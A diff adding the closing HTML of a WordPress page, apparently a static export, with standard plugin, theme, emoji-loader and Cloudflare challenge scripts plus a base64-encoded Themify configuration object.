+      src="data:text/javascript;base64,dmFyIHRiTG9jYWxTY3JpcHQgPSB7ImZ1bGx3aWR0aF9zdXBwb3J0IjoiMSIsInNjcm9sbEhpZ2hsaWdodCI6eyJzcGVlZCI6OTAwLjAwOTk5OTk5OTk5OTk5MDkwNTA1Mjk4MjI3MDcxNzYyMDg0OTYwOTM3NX0sImFkZG9ucyI6W119Owp2YXIgdGhlbWlmeV92YXJzID0geyJicmVha3BvaW50cyI6eyJ0YWJsZXRfbGFuZHNjYXBlIjpbNzY5LDEwMjRdLCJ0YWJsZXQiOls2MDEsNzY4XSwibW9iaWxlIjo2MDB9LCJ3cCI6IjcuMS4zIiwiYWpheF91cmwiOiJodHRwczovLzQ0NDQ0MjIyMS54eXovd3AtYWRtaW4vYWRtaW4tYWpheC5waHAiLCJub25jZSI6ImNhOTlkNjBhZjUiLCJhenVyZV9rZXkiOiIiLCJvc21fdGlsZV91cmwiOiJodHRwczovL3tzfS5iYXNlbWFwcy5jYXJ0b2Nkbi5jb20vcmFzdGVydGlsZXMvdm95YWdlci97en0ve3h9L3t5fXtyfS5wbmciLCJvc21fdGlsZV9hdHRyaWJ1dGlvbiI6Ilx1MDBhOSA8YSBocmVmPVwiaHR0cHM6Ly93d3cub3BlbnN0cmVldG1hcC5vcmcvY29weXJpZ2h0XCI+T3BlblN0cmVldE1hcDwvYT4gY29udHJpYnV0b3JzIFx1MDBhOSA8YSBocmVmPVwiaHR0cHM6Ly9jYXJ0by5jb20vYXR0cmlidXRpb25zXCI+Q0FSVE88L2E+IiwibWVudV90b29sdGlwcyI6W10sInBsdWdpbl91cmwiOiJodHRwczovLzQ0NDQ0MjIyMS54eXovd3AtY29udGVudC9wbHVnaW5zIiwiY29udGVudF91cmwiOiJodHRwczovLzQ0NDQ0MjIyMS54eXovd3AtY29udGVudCIsImluY2x1ZGVzX3VybCI6Imh0dHBzOi8vNDQ0NDQyMjIxLnh5ei93cC1pbmNsdWRlcy8iLCJsYXp5X3RocmVzaG9sZCI6IjMwMCIsImVtYWlsU3ViIjoiQ2hlY2sgdGhpcyBvdXQhIiwibm9wIjoiQ2hlY2sgdGhpcyBvdXQhIiwibGlnaHRib3giOnsiaTE4biI6eyJ0Q291bnRlciI6IiVjdXJyJSBvZiAldG90YWwlIn19fTs="
+    ></script>
+    <!--/noptimize-->
+    <!--/noindex-->
+    <!--googleon:all-->
+    <script
+      id="themify-main-script-js"
+      defer="defer"
+      data-v="7.8.3"
+      data-pl-href="https://territorygeneration.com.au/wp-content/plugins/fake.css"
+      data-no-optimize="1"
+      data-noptimize="1"
+      src="/wp-content/plugins/themify-builder/themify/js/main.js?ver=7.8.3"
+    ></script>
+    <script
+      id="wp-hooks-js"
+      src="/wp-includes/js/dist/hooks.min.js?ver=f0f188028580e8dc1255"
+    ></script>
+    <script
+      id="wp-i18n-js"
+      src="/wp-includes/js/dist/i18n.min.js?ver=1dfe7db3940c23ea9216"
+    ></script>
+    <script id="wp-i18n-js-after">
+      wp.i18n.setLocaleData({ "text direction\u0004ltr": ["ltr"] });
+      //# sourceURL=wp-i18n-js-after
+    </script>
+    <script
+      id="swv-js"
+      src="/wp-content/plugins/contact-form-7/includes/swv/js/index.js?ver=6.2.2"
+    ></script>
+    <script id="contact-form-7-js-translations">
+      (function (domain, translations) {
+        var localeData =
+          translations.locale_data[domain] || translations.locale_data.messages;
+        localeData[""].domain = domain;
+        wp.i18n.setLocaleData(localeData, domain);
+      })("contact-form-7", {
+        "translation-revision-date": "2024-03-18 08:28:25+0000",
+        generator: "GlotPress\/4.0.3",
+        domain: "messages",
+        locale_data: {
+          messages: {
+            "": {
+              domain: "messages",
+              "plural-forms": "nplurals=2; plural=n != 1;",
+              lang: "en_AU",
+            },
+            "Error:": ["Error:"],
+          },
+        },
+        comment: { reference: "includes\/js\/index.js" },
+      });
+      //# sourceURL=contact-form-7-js-translations
+    </script>
+    <script id="contact-form-7-js-before">
+      var wpcf7 = {
+        api: {
+          root: "\/wp-json\/",
+          namespace: "contact-form-7\/v1",
+        },
+      };
+      //# sourceURL=contact-form-7-js-before
+    </script>
+    <script
+      id="contact-form-7-js"
+      defer="defer"
+      src="/wp-content/plugins/contact-form-7/includes/js/index.js?ver=6.2.2"
+    ></script>
+    <script id="pt-cv-content-views-script-js-extra">
+      var PT_CV_PUBLIC = {
+        _prefix: "pt-cv-",
+        page_to_show: "5",
+        _nonce: "bb1a8d873a",
+        is_admin: "",
+        is_mobile: "",
+        ajaxurl: "/wp-admin/admin-ajax.php",
+        lang: "",
+        loading_image_src:
+          "data:image/gif;base64,R0lGODlhDwAPALMPAMrKygwMDJOTkz09PZWVla+vr3p6euTk5M7OzuXl5TMzMwAAAJmZmWZmZszMzP///yH/C05FVFNDQVBFMi4wAwEAAAAh+QQFCgAPACwAAAAADwAPAAAEQvDJaZaZOIcV8iQK8VRX4iTYoAwZ4iCYoAjZ4RxejhVNoT+mRGP4cyF4Pp0N98sBGIBMEMOotl6YZ3S61Bmbkm4mAgAh+QQFCgAPACwAAAAADQANAAAENPDJSRSZeA418itN8QiK8BiLITVsFiyBBIoYqnoewAD4xPw9iY4XLGYSjkQR4UAUD45DLwIAIfkEBQoADwAsAAAAAA8ACQAABC/wyVlamTi3nSdgwFNdhEJgTJoNyoB9ISYoQmdjiZPcj7EYCAeCF1gEDo4Dz2eIAAAh+QQFCgAPACwCAAAADQANAAAEM/DJBxiYeLKdX3IJZT1FU0iIg2RNKx3OkZVnZ98ToRD4MyiDnkAh6BkNC0MvsAj0kMpHBAAh+QQFCgAPACwGAAAACQAPAAAEMDC59KpFDll73HkAA2wVY5KgiK5b0RRoI6MuzG6EQqCDMlSGheEhUAgqgUUAFRySIgAh+QQFCgAPACwCAAIADQANAAAEM/DJKZNLND/kkKaHc3xk+QAMYDKsiaqmZCxGVjSFFCxB1vwy2oOgIDxuucxAMTAJFAJNBAAh+QQFCgAPACwAAAYADwAJAAAEMNAs86q1yaWwwv2Ig0jUZx3OYa4XoRAfwADXoAwfo1+CIjyFRuEho60aSNYlOPxEAAAh+QQFCgAPACwAAAIADQANAAAENPA9s4y8+IUVcqaWJ4qEQozSoAzoIyhCK2NFU2SJk0hNnyEOhKR2AzAAj4Pj4GE4W0bkJQIAOw==",
+        is_mobile_tablet: "",
+        sf_no_post_found: "No posts found.",
+        lf__separator: ",",
+      };
+      var PT_CV_PAGINATION = {
+        first: "\u00ab",
+        prev: "\u2039",
+        next: "\u203a",
+        last: "\u00bb",
+        goto_first: "Go to first page",
+        goto_prev: "Go to previous page",
+        goto_next: "Go to next page",
+        goto_last: "Go to last page",
+        current_page: "Current page is",
+        goto_page: "Go to page",
+      };
+      //# sourceURL=pt-cv-content-views-script-js-extra
+    </script>
+    <script
+      id="pt-cv-content-views-script-js"
+      src="/wp-content/plugins/content-views-query-and-display-post-page/public/assets/js/cv.js?ver=4.5.1.2"
+    ></script>
+    <script
+      id="pt-cv-public-pro-script-js"
+      src="/wp-content/plugins/pt-content-views-pro/public/assets/js/cvpro.min.js?ver=7.4.1"
+    ></script>
+    <script
+      id="ssp-form-validation-js"
+      src="/wp-content/plugins/simply-static-pro/assets/ssp-form-validation.js?ver=2.7.0"
+    ></script>
+    <script
+      id="ssp-google-recaptcha-js"
+      src="https://www.google.com/recaptcha/api.js?render=6Lf1OmwtAAAAAPmKQk4TERA_eQ-v2cV_psJibs_V"
+    ></script>
+    <script
+      async
+      data-wp-strategy="async"
+      fetchpriority="low"
+      id="comment-reply-js"
+      src="/wp-includes/js/comment-reply.min.js?ver=7.1.3"
+    ></script>
+    <script id="jquery-ui-core-js-before">
+      jQuery.uiBackCompat = true;
+      //# sourceURL=jquery-ui-core-js-before
+    </script>
+    <script
+      id="jquery-ui-core-js"
+      src="/wp-includes/js/jquery/ui/core.min.js?ver=1.14.2"
+    ></script>
+    <script
+      id="modernizr-js"
+      src="/wp-content/themes/customizr-pro/assets/front/js/libs/modernizr.min.js?ver=2.4.27"
+    ></script>
+    <script id="wp-emoji-settings" type="application/json">
+      {
+        "baseUrl": "https://s.w.org/images/core/emoji/17.0.2/72x72/",
+        "ext": ".png",
+        "svgUrl": "https://s.w.org/images/core/emoji/17.0.2/svg/",
+        "svgExt": ".svg",
+        "source": {
+          "concatemoji": "/wp-includes/js/wp-emoji-release.min.js?ver=7.1.3"
+        }
+      }
+    </script>
+    <script type="module">
+      /*! This file is auto-generated */
+      var e = "script#wp-emoji-settings",
+        t = document.querySelector(e);
+      if (!(t instanceof HTMLScriptElement))
+        throw new Error("Element missing: " + e);
+      const r = JSON.parse(t.text),
+        s = ((window._wpemojiSettings = r), "wpEmojiSettingsSupports"),
+        o = ["flag", "emoji"];
+      function i(e) {
+        try {
+          var t = { supportTests: e, timestamp: new Date().valueOf() };
+          sessionStorage.setItem(s, JSON.stringify(t));
+        } catch (e) {}
+      }
+      function c(e, t, n) {
+        (e.clearRect(0, 0, e.canvas.width, e.canvas.height),
+          e.fillText(t, 0, 0));
+        t = new Uint32Array(
+          e.getImageData(0, 0, e.canvas.width, e.canvas.height).data,
+        );
+        (e.clearRect(0, 0, e.canvas.width, e.canvas.height),
+          e.fillText(n, 0, 0));
+        const r = new Uint32Array(
+          e.getImageData(0, 0, e.canvas.width, e.canvas.height).data,
+        );
+        return t.every((e, t) => e === r[t]);
+      }
+      function p(e, t) {
+        (e.clearRect(0, 0, e.canvas.width, e.canvas.height),
+          e.fillText(t, 0, 0));
+        var n = e.getImageData(16, 16, 1, 1);
+        for (let e = 0; e < n.data.length; e++) if (0 !== n.data[e]) return !1;
+        return !0;
+      }
+      function u(e, t, n, r) {
+        switch (t) {
+          case "flag":
+            return n(
+              e,
+              "\ud83c\udff3\ufe0f\u200d\u26a7\ufe0f",
+              "\ud83c\udff3\ufe0f\u200b\u26a7\ufe0f",
+            )
+              ? !1
+              : !n(
+                  e,
+                  "\ud83c\udde8\ud83c\uddf6",
+                  "\ud83c\udde8\u200b\ud83c\uddf6",
+                ) &&
+                  !n(
+                    e,
+                    "\ud83c\udff4\udb40\udc67\udb40\udc62\udb40\udc65\udb40\udc6e\udb40\udc67\udb40\udc7f",
+                    "\ud83c\udff4\u200b\udb40\udc67\u200b\udb40\udc62\u200b\udb40\udc65\u200b\udb40\udc6e\u200b\udb40\udc67\u200b\udb40\udc7f",
+                  );
+          case "emoji":
+            return !r(e, "\ud83e\u1fac8");
+        }
+        return !1;
+      }
+      function f(e, t, n, r) {
+        let a;
+        const s = (a =
+            "undefined" != typeof WorkerGlobalScope &&
+            self instanceof WorkerGlobalScope
+              ? new OffscreenCanvas(300, 150)
+              : document.createElement("canvas")).getContext("2d", {
+            willReadFrequently: !0,
+          }),
+          o = ((s.textBaseline = "top"), (s.font = "600 32px Arial"), {});
+        return (
+          e.forEach((e) => {
+            o[e] = t(s, e, n, r);
+          }),
+          o
+        );
+      }
+      function a(e) {
+        var t = document.createElement("script");
+        ((t.src = e), (t.defer = !0), document.head.appendChild(t));
+      }
+      ((r.supports = { everything: !0, everythingExceptFlag: !0 }),
+        new Promise((t) => {
+          let n = (function () {
+            try {
+              var e = JSON.parse(sessionStorage.getItem(s));
+              if (
+                "object" == typeof e &&
+                "number" == typeof e.timestamp &&
+                new Date().valueOf() < e.timestamp + 604800 &&
+                "object" == typeof e.supportTests
+              )
+                return e.supportTests;
+            } catch (e) {}
+            return null;
+          })();
+          if (!n) {
+            if (
+              "undefined" != typeof Worker &&
+              "undefined" != typeof OffscreenCanvas &&
+              "undefined" != typeof URL &&
+              URL.createObjectURL &&
+              "undefined" != typeof Blob
+            )
+              try {
+                var e =
+                    "postMessage(" +
+                    f.toString() +
+                    "(" +
+                    [
+                      JSON.stringify(o),
+                      u.toString(),
+                      c.toString(),
+                      p.toString(),
+                    ].join(",") +
+                    "));",
+                  r = new Blob([e], { type: "text/javascript" });
+                const a = new Worker(URL.createObjectURL(r), {
+                  name: "wpTestEmojiSupports",
+                });
+                return void (a.onmessage = (e) => {
+                  (i((n = e.data)), a.terminate(), t(n));
+                });
+              } catch (e) {}
+            i((n = f(o, u, c, p)));
+          }
+          t(n);
+        }).then((e) => {
+          for (const n in e)
+            ((r.supports[n] = e[n]),
+              (r.supports.everything = r.supports.everything && r.supports[n]),
+              "flag" !== n &&
+                (r.supports.everythingExceptFlag =
+                  r.supports.everythingExceptFlag && r.supports[n]));
+          var t;
+          ((r.supports.everythingExceptFlag =
+            r.supports.everythingExceptFlag && !r.supports.flag),
+            r.supports.everything ||
+              ((t = r.source || {}).concatemoji
+                ? a(t.concatemoji)
+                : t.wpemoji && t.twemoji && (a(t.twemoji), a(t.wpemoji))));
+        }));
+      //# sourceURL=/wp-includes/js/wp-emoji-loader.min.js
+    </script>
+    <script id="fpu-front-localized">
+      var FPUFront = {
+        Spanvalue: "4",
+        ThemeName: "customizr-pro",
+        imageCentered: "1",
+        smartLoad: "1",
+      };
+    </script>
+    <script id="fpu-front-script">
+      var FPUFront = FPUFront || {
+        Spanvalue: 4,
+        ThemeName: "",
+        imageCentered: 1,
+        smartLoad: 0,
+        DisableReorderingFour: 0,
+      };
+      window.jQuery &&
+        jQuery(function (a) {
+          "use strict";
+          function b() {
+            var a = !1;
+            switch (d) {
+              case "6":
+                c.width() <= 480 && !f.hasClass("fpc-span12")
+                  ? (f.removeClass(e).addClass("fpc-span12"), (a = !0))
+                  : c.width() > 480 &&
+                    f.hasClass("fpc-span12") &&
+                    (f.removeClass("fpc-span12").addClass(e), (a = !0));
+                break;
+              case "3":
+                if (FPUFront.DisableReorderingFour) return;
+                c.width() <= 950 && !f.hasClass("fpc-span12")
+                  ? (f.removeClass(e).addClass("fpc-span12"), (a = !0))
+                  : c.width() > 950 &&
+                    f.hasClass("fpc-span12") &&
+                    (f.removeClass("fpc-span12").addClass(e), (a = !0));
+                break;
+              default:
+                c.width() <= 767 && !f.hasClass("fpc-span12")
+                  ? (f.removeClass(e).addClass("fpc-span12"), (a = !0))
+                  : c.width() > 767 &&
+                    f.hasClass("fpc-span12") &&
+                    (f.removeClass("fpc-span12").addClass(e), (a = !0));
+            }
+            a && f.find("img").trigger("block_resized");
+          }
+          var c = a(".fpc-container"),
+            d = FPUFront.Spanvalue || 4,
+            e = "fpc-span" + d,
+            f = a("." + e, c);
+          (a("body").addClass(FPUFront.ThemeName),
+            a(".fpc-widget-front")
+              .on("mouseenter", function () {
+                a(this).addClass("hover");
+              })
+              .on("mouseleave", function () {
+                a(this).removeClass("hover");
+              }),
+            "function" == typeof jQuery.fn.centerImages &&
+              a(".fpc-widget-front .thumb-wrapper").centerImages({
+                enableCentering: 1 == FPUFront.imageCentered,
+                enableGoldenRatio: !1,
+                disableGRUnder: 0,
+                zeroTopAdjust: 1,
+                leftAdjust: 2,
+                oncustom: [
+                  "smartload",
+                  "simple_load",
+                  "block_resized",
+                  "fpu-recenter",
+                ],
+              }));
+          var g = function (b) {
+            0 !== b.length &&
+              b.map(function (b, c) {
+                (a(c).load(function () {
+                  a(c).trigger("simple_load");
+                }),
+                  a(c)[0] && a(c)[0].complete && a(c).load());
+              });
+          };
+          (FPUFront.smartLoad
+            ? a(".fpc-widget-front .fp-thumb-wrapper")
+                .find("img:not(.tc-holder-img)")
+                .each(function () {
+                  a(this).data("czr-smart-loaded") && g(a(this));
+                })
+            : g(
+                a(".fpc-widget-front .fp-thumb-wrapper").find(
+                  "img:not(.tc-holder-img)",
+                ),
+              ),
+            1 == FPUFront.imageCentered &&
+              setTimeout(function () {
+                g(a(".fpc-widget-front").find("img.tc-holder-img"));
+              }, 100),
+            b(),
+            a(window).on("resize", function () {
+              setTimeout(b, 200);
+            }),
+            a.browser &&
+              a.browser.msie &&
+              ("8.0" === a.browser.version ||
+                "9.0" === a.browser.version ||
+                "10.0" === a.browser.version) &&
+              a("body").addClass("ie"));
+        });
+    </script>
+
+    <div id="tc-footer-btt-wrapper" class="tc-btt-wrapper right">
+      <i class="btt-arrow"></i>
+    </div>
+    <script>
+      (function () {
+        function c() {
+          var b =
+            a.contentDocument || (a.contentWindow && a.contentWindow.document);
+          if (b) {
+            var d = b.createElement("script");
+            d.innerHTML =
+              "window.__CF$cv$params={r:'a4dd42b0ebaae7c5',t:'MTc5MjU1NDIzMg=='};var a=document.createElement('script');a.src='/cdn-cgi/challenge-platform/scripts/jsd/main.js';document.getElementsByTagName('head')[0].appendChild(a);";
+            b.getElementsByTagName("head")[0].appendChild(d);
+          }
+        }
+        if (document.body) {
+          var a = document.createElement("iframe");
+          a.height = 1;
+          a.width = 1;
+          a.style.position = "absolute";
+          a.style.top = 0;
+          a.style.left = 0;
+          a.style.border = "none";
+          a.style.visibility = "hidden";
+          document.body.appendChild(a);
+          if ("loading" !== document.readyState) c();
+          else if (window.addEventListener)
+            document.addEventListener("DOMContentLoaded", c);
+          else {
+            var e = document.onreadystatechange || function () {};
+            document.onreadystatechange = function (b) {
+              e(b);
+              "loading" !== document.readyState &&
+                ((document.onreadystatechange = e), c());
+            };
+          }
+        }
+      })();
+    </script>
+  </body>
+</html>
